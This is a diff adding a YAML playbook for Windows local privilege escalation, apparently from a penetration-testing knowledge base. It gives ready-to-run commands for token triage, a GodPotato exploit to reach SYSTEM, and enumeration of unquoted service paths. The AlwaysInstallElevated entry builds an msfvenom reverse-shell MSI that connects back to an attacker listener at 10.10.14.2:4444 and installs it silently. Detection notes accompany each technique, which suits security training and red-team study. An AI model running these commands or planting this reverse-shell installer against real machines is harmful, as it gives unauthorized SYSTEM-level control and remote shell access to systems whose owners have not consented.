@@ -1,0 +1,88 @@
+id: windows-privesc
+title: Windows Local Privilege Escalation
+category: privesc
+description: Comprehensive methodology for escalating privileges on Windows machines. Covers SeImpersonate (Potato attacks), Unquoted Service Paths, Modifiable Services, and AlwaysInstallElevated MSI.
+triggers: {}
+tags:
+  - windows
+  - privesc
+  - potato
+  - services
+  - msi
+techniques:
+  - id: win-privs-triage
+    title: Current Privileges & Token Triage (whoami /priv)
+    phase: enumeration
+    purpose: Check enabled tokens and privileges for SeImpersonatePrivilege, SeAssignPrimaryToken, or SeBackupPrivilege.
+    commands:
+      - cmd: whoami /priv
+    expectedOutput:
+      - Privilege Name                Description                               State
+      - SeImpersonatePrivilege        Impersonate a client after authentication Enabled
+      - SeBackupPrivilege             Back up files and directories             Disabled
+    commonMistakes:
+      - Ignoring `SeImpersonatePrivilege`; service accounts like `iis apppool\...` or `LOCAL SERVICE` almost always have it enabled.
+    why: Token privileges like SeImpersonate/SeBackup/SeDebug are frequently abusable for SYSTEM; triage decides the escalation path.
+    detection: whoami /priv itself is passive, but the follow-on abuse (token impersonation, LSASS access) is what EDR flags.
+    references:
+      - https://lolbas-project.github.io/
+    tags:
+      - windows
+      - privesc
+      - tokens
+  - id: win-godpotato-exploit
+    title: Potato Exploit (SeImpersonatePrivilege -> SYSTEM)
+    phase: exploitation
+    purpose: Abuse DCOM / RPC impersonation to elevate from service account to NT AUTHORITY\SYSTEM.
+    commands:
+      - cmd: GodPotato-NET4.exe -cmd "cmd.exe /c whoami"
+    expectedOutput:
+      - '[*] Impersonate token result: 0'
+      - '[*] Process created: C:\Windows\system32\cmd.exe'
+      - nt authority\system
+    commonMistakes:
+      - 'Target OS version determines potato flavor: Windows 10/Server 2019+ use `GodPotato`, older use `JuicyPotato`.'
+    why: SeImpersonatePrivilege lets a process impersonate a more-privileged token coerced from a local RPC/COM service, reaching SYSTEM.
+    detection: Named-pipe/COM coercion plus a token-impersonation chain ending in a SYSTEM process — a well-known EDR detection.
+    references:
+      - https://lolbas-project.github.io/
+    tags:
+      - windows
+      - privesc
+      - potato
+  - id: win-unquoted-services
+    title: Unquoted Service Paths Discovery
+    phase: enumeration
+    purpose: Find Windows services with unquoted paths containing spaces that allow DLL/EXE hijacking in parent directories.
+    commands:
+      - cmd: wmic service get name,displayname,pathname,startmode |findstr /i "Auto" |findstr /i /v "C:\Windows\\" |findstr /i /v """
+    expectedOutput:
+      - My Service    C:\Program Files\Custom App\service.exe    Auto
+    commonMistakes:
+      - Path must contain spaces (e.g. `Program Files`) without surrounding quotation marks.
+    why: An unquoted service path with spaces lets Windows execute an attacker-planted binary earlier in the path, run as the service account.
+    detection: A new executable appearing in a service path directory and service restart (7036/7045) events.
+    references:
+      - https://lolbas-project.github.io/
+    tags:
+      - windows
+      - privesc
+      - services
+  - id: win-always-install-elevated
+    title: AlwaysInstallElevated Registry MSI Escalation
+    phase: exploitation
+    purpose: If AlwaysInstallElevated is set to 1 in both HKLM and HKCU, any low-privileged user can run an MSI installer with SYSTEM privileges.
+    commands:
+      - cmd: msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST|10.10.14.2}} LPORT=4444 -f msi -o setup.msi && msiexec /quiet /qn /i setup.msi
+    expectedOutput:
+      - '[Kali Listener: Connection received from {{TARGET}} -> NT AUTHORITY\SYSTEM]'
+    commonMistakes:
+      - Must be enabled in BOTH `HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer` AND `HKCU\...`.
+    why: When AlwaysInstallElevated is 1 in both HKLM and HKCU, the Windows Installer runs any MSI as SYSTEM, so a crafted MSI from a standard user escalates directly.
+    detection: Msiexec installing an unsigned MSI from a user-writable path, spawning a child process as SYSTEM — anomalous installer parentage (event 1040/11707).
+    references:
+      - https://lolbas-project.github.io/
+    tags:
+      - windows
+      - privesc
+      - misconfig
